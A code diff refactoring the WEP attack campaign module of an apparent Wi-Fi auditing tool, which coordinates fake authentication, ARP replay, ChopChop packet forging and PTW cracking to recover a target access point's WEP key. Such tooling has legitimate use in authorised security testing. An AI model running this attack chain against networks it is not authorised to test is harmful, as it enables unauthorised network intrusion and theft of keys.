@@ -22,17 +22,18 @@ from __future__ import annotations
 import asyncio
 import logging
 from concurrent.futures import ProcessPoolExecutor
-from typing import Callable, Optional
+from typing import Optional
 
-from rich.markup import escape
 
 from wifit3.models import AccessPoint
-from wifit3.dot11 import random_client_mac, str_to_mac
-from wifit3.wlan.lease import SPOOFABLE
+from wifit3.wlan.array import WlanArray
+from wifit3.dot11 import str_to_mac
+from wifit3.campaigns import treelog
 from wifit3.campaigns.campaign import Campaign
 from wifit3.campaigns.wep.fake_auth import WepFakeAuth
 from wifit3.campaigns.wep.arp_replay import WepArpReplay
 from wifit3.campaigns.wep.chopchop import WepChopChop
+from wifit3.wlan.lease import Lease
 from wifit3.crack.wep import (
     PtwCracker,
     keystream_from_arp_cipher,
@@ -42,12 +43,12 @@ logger = logging.getLogger(__name__)
 
 
 def _key_markup(key: bytes) -> str:
-    """The recovered key as an unmissable black-on-cyan block (matching the
-    Focus CAPTURE panel), with the ASCII form when it's a printable word."""
+    """The recovered key as a green badge (like the PSK and the Focus CAPTURE panel), with the ASCII form
+    when it's a printable word."""
     ascii_hint = (
         f' = "{key.decode("ascii")}"' if all(0x20 <= b < 0x7F for b in key) else ""
     )
-    return f"[bold black on cyan] ✓ CRACKED WEP KEY: {key.hex()}{ascii_hint} [/bold black on cyan]"
+    return treelog.on_green(f"✓ WEP key: {key.hex()}{ascii_hint}")
 
 
 class WepCampaign(Campaign):
@@ -55,7 +56,6 @@ class WepCampaign(Campaign):
 
     button_id = "btn-gen-ivs"
     key = "wep"
-    hotkey = ("r", "Replay")
     idle_label = "ARP Replay"
     run_label = "Stop Replay"
     idle_variant = "success"
@@ -63,7 +63,7 @@ class WepCampaign(Campaign):
 
     @classmethod
     def visible(cls, ap) -> bool:
-        return (getattr(ap, "encryption", None) or "").upper() == "WEP"
+        return (ap.encryption or "").upper() == "WEP"
 
     @classmethod
     def ineligible_reason(cls, ap) -> Optional[str]:
@@ -72,18 +72,10 @@ class WepCampaign(Campaign):
             return "hidden SSID: can't associate"
         return None
 
-    def __init__(
-        self,
-        array,
-        target: AccessPoint,
-        log_callback: Optional[Callable[[str], None]] = None,
-    ):
-        super().__init__(ap=target, array=array)
-        self.target = target
-        self._log = log_callback or (lambda _m: None)
+    def __init__(self, array: WlanArray, ap: AccessPoint):
+        super().__init__(array, ap)
         self._active = False
-        self._lease = None           # campaign-lifetime hold: STA MAC + channel
-        self._own_fallback = None    # STA MAC we registered ourselves on a can't-AM card
+        self._lease: Optional[Lease] = None           # campaign-lifetime hold: STA MAC + channel
 
         self.cracker = PtwCracker()
         self.recovered_key: Optional[bytes] = None
@@ -94,50 +86,29 @@ class WepCampaign(Campaign):
 
         # ChopChop is a "manufacture an ARP seed" sub-mode the user toggles mid-campaign.
         self.chop: Optional[WepChopChop] = None
-
-        self.fake_auth = WepFakeAuth(self.iface, target, log_callback=self._log)
-        self.replay = WepArpReplay(
-            self.iface,
-            target,
-            self.array.wep_store,
-            # Replays are re-addressed to come FROM our associated fake-auth STA.
-            source_mac=self.fake_auth.source_mac,
-            # Only burst while we're actually associated.
-            ensure_associated=self.fake_auth.ensure_associated,
-            # A replay stall asks for an immediate re-auth instead of
-            # discarding the (working) seed.
-            request_reauth=self.fake_auth.request_reauth,
-            log_callback=self._log,
-        )
+        # Built on the leased device once _loop holds the lease.
+        self.fake_auth: Optional[WepFakeAuth] = None
+        self.replay: Optional[WepArpReplay] = None
 
     async def _loop(self) -> None:
         """Hold one lease (STA MAC + channel) for the campaign, then run fake-auth + ARP replay and
         supervise the PTW crack. The STA stays own-registered so our fixed-IV ARP isn't recounted."""
         self._active = True
-        self._log(
-            f"[bold green]ARP Replay starting[/bold green] on "
-            f"[bold]{escape(self.target.ssid or '<hidden>')}[/bold]"
-        )
-        # The lease arms active monitor (random STA for SPOOFABLE, the card's own for FIXED_MAC),
-        # registers that STA as own and holds it for the whole run. fake-auth, replay and chopchop
-        # share this MAC.
-        self._lease = self.array.lease(channel=self.target.channel, fake_mac=SPOOFABLE,
-                                       bssid=self.target.bssid, iface=self.iface)
+        # The lease registers our STA MAC as own and holds it for the whole run. fake-auth, replay and
+        # chopchop share this MAC.
+        self._lease = self.array.lease(channel=self.ap.channel, bssid=str_to_mac(self.ap.bssid))
         await self._lease.acquire()
-        if self._lease.mac:
-            source_mac = str_to_mac(self._lease.mac)
-        else:
-            # A card that can't active-monitor: the lease armed/registered nothing, so pick a random
-            # STA and register it ourselves to keep the own-TX (fixed-IV) drop for the whole replay.
-            source_mac = random_client_mac()
-            self._own_fallback = self.array.register_own_mac(source_mac)
-        self.fake_auth.source_mac = source_mac
-        self.replay.source_mac = source_mac
+        source_mac = self._lease.active_monitor_mac
+        self.fake_auth = WepFakeAuth(self._lease.iface, self.ap, source_mac=source_mac,
+                                     log_callback=self.log)
+        self.replay = WepArpReplay(self._lease.iface, self.ap, self.array.wep_store,
+                                   fake_auth=self.fake_auth, source_mac=source_mac,
+                                   log_callback=self.log)
         self.fake_auth.start()
         self.replay.start()
         # One reusable worker process for the crack search
         self._crack_pool = ProcessPoolExecutor(max_workers=1)
-        logger.info("[WEP-Campaign] Started on %s", self.target.bssid)
+        logger.info("[WEP-Campaign] Started on %s", self.ap.bssid)
 
         loop = asyncio.get_event_loop()
         while not self.stopped and self.recovered_key is None:
@@ -146,7 +117,7 @@ class WepCampaign(Campaign):
                 if self.stopped:
                     return
                 await asyncio.sleep(0.2)
-            samples = self.array.wep_store.crack_samples(self.target.bssid)
+            samples = self.array.wep_store.crack_samples(self.ap.bssid)
             for iv, cipher in samples[self._crack_cursor:]:
                 self.cracker.feed(iv, keystream_from_arp_cipher(cipher))
             self._crack_cursor = len(samples)
@@ -154,10 +125,7 @@ class WepCampaign(Campaign):
                 continue
             if not self._crack_started:
                 self._crack_started = True
-                self._log(
-                    "[bold cyan]Cracking Key[/bold cyan] with "
-                    ">10k IVs [dim](may require >40K)[/dim]"
-                )
+                self.log(treelog.branch("cracking with [cyan]10,000[/cyan] IVs [dim](may need 40,000+)[/dim]"))
             # Ship the (picklable) cracker to the worker.
             try:
                 key = await loop.run_in_executor(self._crack_pool, self.cracker.recover)
@@ -166,8 +134,8 @@ class WepCampaign(Campaign):
                 continue   # retry next tick on a fresh snapshot
             if key is not None:
                 self.recovered_key = key
-                self.target.wep_key = key   # persist on the AP (Save / UI)
-                self._log(_key_markup(key))
+                self.ap.wep_key = key   # persist on the AP (Save / UI)
+                self.log(treelog.branch(_key_markup(key)))
                 # Done: stop transmitting (replay + fake-auth keepalive).
                 self.replay.stop()
                 self.fake_auth.stop()
@@ -183,37 +151,35 @@ class WepCampaign(Campaign):
         if self.chop is not None:
             self.chop.stop()
             self.chop = None
-            self._log("[dim]· ChopChop stopped (Generate IVs ended)[/dim]")
-        # Stop replay (TX) before releasing the lease that disarms the card.
-        self.replay.stop()
-        self.fake_auth.stop()
-        if self._own_fallback is not None:
-            self.array.unregister_own_mac(self._own_fallback)
-            self._own_fallback = None
+        # Stop replay (TX) before releasing the lease that exits active monitor.
+        if self.replay is not None:
+            self.replay.stop()
+        if self.fake_auth is not None:
+            self.fake_auth.stop()
         if self._lease is not None:
             await self._lease.release()   # exit active monitor + restore channel
             self._lease = None
         self._active = False
         # Quiet when we stopped because we WON
         if self.recovered_key is None:
-            self._log("[bold red]✗ Generate IVs stopped.[/bold red]")
-        logger.info("[WEP-Campaign] Stopped on %s", self.target.bssid)
+            self.log(treelog.leaf(treelog.on_red("ARP Replay stopped")))
+        logger.info("[WEP-Campaign] Stopped on %s", self.ap.bssid)
 
     # ---- ChopChop sub-mode --------------------------------------------------
 
     def start_chop(self) -> None:
         """Switch to ChopChop: pause replay + run WepChopChop."""
-        if not self._active or self.chop is not None:
+        if not self._active or self.replay is None or self.chop is not None:
             return
         self.replay.pause()
         self.chop = WepChopChop(
-            self.iface,
-            self.target,
+            self._lease.iface,
+            self.ap,
             self.array.wep_store,
             source_mac=self.fake_auth.source_mac,
             on_forged_arp=self._on_chop_success,
-            ensure_associated=self.fake_auth.ensure_associated,
-            log_callback=self._log,
+            fake_auth=self.fake_auth,
+            log_callback=self.log,
         )
         self.chop.start()
 
@@ -227,7 +193,7 @@ class WepCampaign(Campaign):
     def _on_chop_success(self, forged_frame: bytes) -> None:
         """Chop FORGED a broadcast ARP (from recovered keystream)."""
         self.chop = None
-        self.array.wep_store.record_broadcast_frame(self.target.bssid, forged_frame)
+        self.array.wep_store.record_broadcast_frame(self.ap.bssid, forged_frame)
         self.replay.resume()
 
     def check_auto_stop(self) -> bool:
@@ -246,17 +212,17 @@ class WepCampaign(Campaign):
 
     def status_under_dash(self, array, now: float) -> list[str]:
         from wifit3.ui.focus_model import wep_status_lines
-        return wep_status_lines(self.target, array, self, now)
+        return wep_status_lines(self.ap, array, self, now)
 
     def status_headlines(self, vault) -> list[str]:
         from wifit3.crack.wep import CRACK_READY_THRESHOLD
-        n_ivs = self.target.wep.unique_ivs if getattr(self.target, "wep", None) else 0
-        cracker_samples = getattr(self.cracker, "sample_count", 0)
+        n_ivs = self.ap.wep.unique_ivs if self.ap.wep else 0
+        cracker_samples = self.cracker.sample_count
 
         if self.chop_active:
             action = "Chopping a packet"
         else:
-            state = getattr(self.replay, "state", None)
+            state = self.replay.state if self.replay is not None else "idle"
             action = {
                 "replaying": "Replaying ARP",
                 "testing": "Testing a packet",
